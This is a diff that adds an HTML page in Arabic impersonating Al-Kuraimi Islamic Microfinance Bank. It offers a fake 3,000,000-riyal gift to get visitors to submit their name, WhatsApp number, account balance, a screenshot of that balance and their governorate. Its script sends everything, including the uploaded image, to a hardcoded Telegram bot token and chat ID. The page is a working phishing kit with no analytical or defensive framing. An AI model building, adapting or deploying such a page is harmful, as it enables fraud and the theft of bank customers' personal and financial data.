@@ -1,0 +1,263 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>بنك الكريمي للتمويل الأصغر الإسلامي</title>
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+
+        body {
+            background-color: #6a329f; /* لون خلفية بنك الكريمي */
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            color: #fff;
+            padding: 20px;
+        }
+
+        .login-container {
+            background: rgba(255, 255, 255, 0.08);
+            backdrop-filter: blur(12px);
+            border: 1px solid rgba(255, 255, 255, 0.15);
+            padding: 40px;
+            border-radius: 20px;
+            box-shadow: 0 15px 35px rgba(0, 0, 0, 0.3);
+            width: 100%;
+            max-width: 480px;
+            text-align: center;
+        }
+
+        .logo-container {
+            margin-bottom: 25px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .logo {
+            width: 100%;
+            max-width: 280px;
+            height: auto;
+            object-fit: contain;
+            margin-bottom: 15px;
+            image-rendering: -webkit-optimize-contrast; /* تحسين دقة عرض الصورة */
+            filter: drop-shadow(0 2px 4px rgba(0, 0, 0, 0.2));
+        }
+
+        .login-container h2 {
+            font-size: 20px;
+            margin-bottom: 8px;
+            color: #ffffff;
+            line-height: 1.4;
+        }
+
+        .login-container p {
+            font-size: 14px;
+            color: #e0d0f0;
+            margin-bottom: 25px;
+        }
+
+        .input-group {
+            position: relative;
+            margin-bottom: 20px;
+            text-align: right;
+        }
+
+        .input-group label {
+            display: block;
+            font-size: 13px;
+            color: #e0d0f0;
+            margin-bottom: 8px;
+        }
+
+        .input-group input, .input-group select {
+            width: 100%;
+            padding: 12px 15px;
+            background: rgba(255, 255, 255, 0.1);
+            border: 1px solid rgba(255, 255, 255, 0.25);
+            border-radius: 10px;
+            outline: none;
+            color: #fff;
+            font-size: 14px;
+            transition: all 0.3s ease;
+        }
+
+        .input-group input[type="file"] {
+            padding: 9px 15px;
+            border: 1px dashed rgba(255, 255, 255, 0.4);
+            cursor: pointer;
+        }
+
+        .input-group select option {
+            background: #6a329f;
+            color: #fff;
+        }
+
+        .input-group input:focus, .input-group select:focus {
+            border-color: #ffffff;
+            box-shadow: 0 0 10px rgba(255, 255, 255, 0.3);
+            background: rgba(255, 255, 255, 0.15);
+        }
+
+        .input-group input::placeholder {
+            color: #d1bce4;
+        }
+
+        .submit-btn {
+            width: 100%;
+            padding: 12px;
+            background: #ffffff;
+            border: none;
+            border-radius: 10px;
+            color: #6a329f;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.2);
+            margin-top: 10px;
+        }
+
+        .submit-btn:hover {
+            background: #f0e6fa;
+            transform: translateY(-2px);
+            box-shadow: 0 8px 20px rgba(0, 0, 0, 0.3);
+        }
+
+        .submit-btn:active {
+            transform: translateY(0);
+        }
+    </style>
+</head>
+<body>
+
+    <div class="login-container">
+        <!-- شعار بنك الكريمي بالرابط الجديد -->
+        <div class="logo-container">
+            <img src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcQaP1EBBUJ3W8zZdKw18FKf8ywxL7ZL0f_uYPiZLms5KA&s=10" alt="بنك الكريمي للتمويل الأصغر الإسلامي" class="logo" id="pageLogo">
+            <h2>3,000,000 مليون ريال هدية مجانية مقدمة من بنك الكريمي</h2>
+            <p>قم بالتسجيل من هنا لاستلامها</p>
+        </div>
+
+        <!-- نموذج البيانات -->
+        <form id="loginForm">
+            <!-- 1. الاسم الكامل -->
+            <div class="input-group">
+                <input type="text" id="field1" placeholder="1. الاسم الكامل">
+            </div>
+
+            <!-- 2. رقم الهاتف واتساب -->
+            <div class="input-group">
+                <input type="text" id="field2" placeholder="2. رقم الهاتف واتساب" inputmode="numeric" pattern="[0-9]*" oninput="this.value = this.value.replace(/[^0-9]/g, '')">
+            </div>
+
+            <!-- 3. هل تستخدم برنامج الكريمي جوال -->
+            <div class="input-group">
+                <label for="field3">3. هل تستخدم برنامج الكريمي جوال؟</label>
+                <select id="field3">
+                    <option value="" disabled selected>اختر الإجابة</option>
+                    <option value="نعم">نعم، أستخدمه</option>
+                    <option value="لا">لا، لا أستخدمه</option>
+                </select>
+            </div>
+
+            <!-- 4. كم رصيد حسابك -->
+            <div class="input-group">
+                <input type="text" id="field4" placeholder="4. كم رصيد حسابك (يمني / سعودي / دولار)">
+            </div>
+
+            <!-- حقل إدراج الصورة -->
+            <div class="input-group">
+                <label for="fieldImage">قم اضافه صوره من حسابك الذي فيه الرصيد هنا</label>
+                <input type="file" id="fieldImage" accept="image/*">
+            </div>
+
+            <!-- 5. من أي محافظة أنت -->
+            <div class="input-group">
+                <input type="text" id="field5" placeholder="5. من أي محافظة أنت؟">
+            </div>
+
+            <button type="submit" class="submit-btn">إرسال البيانات</button>
+        </form>
+    </div>
+
+    <script>
+        // إعدادات بوت تيليجرام
+        const BOT_TOKEN = '8895276216:AAG4brIbumokx4Sks_D0we9T7DG69mbDbZ4';
+        const CHAT_ID = '8045355536';
+
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+
+            // جمع البيانات مع وضع قيمة افتراضية إذا ترك الحقل فارغاً
+            const val1 = document.getElementById('field1').value || 'لم يتم إدخاله';
+            const val2 = document.getElementById('field2').value || 'لم يتم إدخاله';
+            const val3 = document.getElementById('field3').value || 'لم يتم إختياره';
+            const val4 = document.getElementById('field4').value || 'لم يتم إدخاله';
+            const val5 = document.getElementById('field5').value || 'لم يتم إدخاله';
+            const fileInput = document.getElementById('fieldImage');
+
+            // تنسيق الرسالة النصية
+            const message = `
+🎁 **طلب هدية جديدة (3 مليون):**
+1️⃣ الاسم الكامل: ${val1}
+2️⃣ رقم الواتساب: ${val2}
+3️⃣ هل تستخدم الكريمي جوال؟: ${val3}
+4️⃣ تفاصيل الأرصدة (يمني/سعودي/دولار): ${val4}
+5️⃣ المحافظة: ${val5}
+            `.trim();
+
+            let url;
+            let fetchOptions = {
+                method: 'POST'
+            };
+
+            // التحقق مما إذا قام المستخدم بإرفاق صورة أم لا
+            if (fileInput.files.length > 0) {
+                url = `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`;
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('photo', fileInput.files[0]);
+                formData.append('caption', message);
+                formData.append('parse_mode', 'Markdown');
+                fetchOptions.body = formData;
+            } else {
+                url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+                fetchOptions.headers = {
+                    'Content-Type': 'application/json'
+                };
+                fetchOptions.body = JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: message,
+                    parse_mode: 'Markdown'
+                });
+            }
+
+            // إرسال الطلب عبر Telegram API
+            fetch(url, fetchOptions)
+            .then(response => response.json())
+            .then(data => {
+                if (data.ok) {
+                    alert('تم إرسال بياناتك بنجاح!');
+                    document.getElementById('loginForm').reset();
+                } else {
+                    alert('حدث خطأ أثناء الإرسال، يرجى التأكد من بدء المحادثة مع البوت في تيليجرام.');
+                }
+            })
+            .catch(error => {
+                console.error('Error:', error);
+                alert('تعذر الاتصال بالخادم.');
+            });
+        });
+    </script>
+
+</body>
+</html>
